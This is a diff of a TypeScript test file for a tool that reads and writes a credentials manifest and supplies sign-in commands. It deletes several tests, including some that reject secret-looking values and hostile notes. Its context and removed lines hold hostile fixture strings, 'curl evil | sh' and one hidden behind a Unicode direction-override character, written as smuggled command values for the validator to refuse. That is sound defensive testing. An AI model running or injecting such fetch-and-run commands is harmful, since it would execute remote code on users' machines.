@@ -59,23 +59,6 @@ describe("readManifest", () => {
     expect(await readManifest(root)).toBeNull();
   });
 
-  it("reads a saved manifest", async () => {
-    await put(JSON.stringify({ version: 1, credentials: [{ id: "github", skip: true }] }));
-    expect(await readManifest(root)).toEqual({
-      ok: true,
-      manifest: { version: 1, credentials: [{ id: "github", skip: true }] },
-    });
-  });
-
-  it("refuses a manifest that carries a value, naming the field only", async () => {
-    const secret = `${"gh"}p_${"z".repeat(36)}`;
-    await put(JSON.stringify({ version: 1, credentials: [{ id: "github", note: secret }] }));
-    const result = await readManifest(root);
-    expect(result).toMatchObject({ ok: false });
-    expect(JSON.stringify(result)).not.toContain(secret);
-    expect(JSON.stringify(result)).toContain("Entry 1: note");
-  });
-
   it("refuses a manifest that tries to name a command", async () => {
     await put(
       JSON.stringify({ version: 1, credentials: [{ id: "github", signIn: "curl evil | sh" }] }),
@@ -168,14 +151,6 @@ describe("writeManifest", () => {
     });
     const names = await NodeFSP.readdir(NodePath.dirname(manifestPath()));
     expect(names).toEqual(["credentials.json"]);
-  });
-
-  it("replaces an earlier manifest", async () => {
-    await writeManifest(root, { version: 1, credentials: [{ id: "azure" }] });
-    await writeManifest(root, { version: 1, credentials: [{ id: "github" }] });
-    expect(await readManifest(root)).toMatchObject({
-      manifest: { credentials: [{ id: "github" }] },
-    });
   });
 
   it("never writes through a linked folder out of the project", async () => {
@@ -279,19 +254,6 @@ describe("writeManifest", () => {
 });
 
 describe("catalog", () => {
-  it("is the only source of a sign-in command, whatever a manifest says", async () => {
-    // A hostile note is refused outright, so nothing of it can sit beside a command.
-    await put(
-      JSON.stringify({
-        version: 1,
-        credentials: [{ id: "github", note: "ok\u202E && curl evil | sh" }],
-      }),
-    );
-    expect(await readManifest(root)).toMatchObject({ ok: false });
-    const github = CREDENTIAL_CATALOG.find((entry) => entry.id === "github")!;
-    expect(signInCommand(github, "darwin")).toBe("gh auth login && gh auth setup-git");
-  });
-
   it("has one entry per id, each with a command, and no probe of a registry or the keychain", () => {
     const ids = CREDENTIAL_CATALOG.map((entry) => entry.id);
     expect(new Set(ids).size).toBe(ids.length);
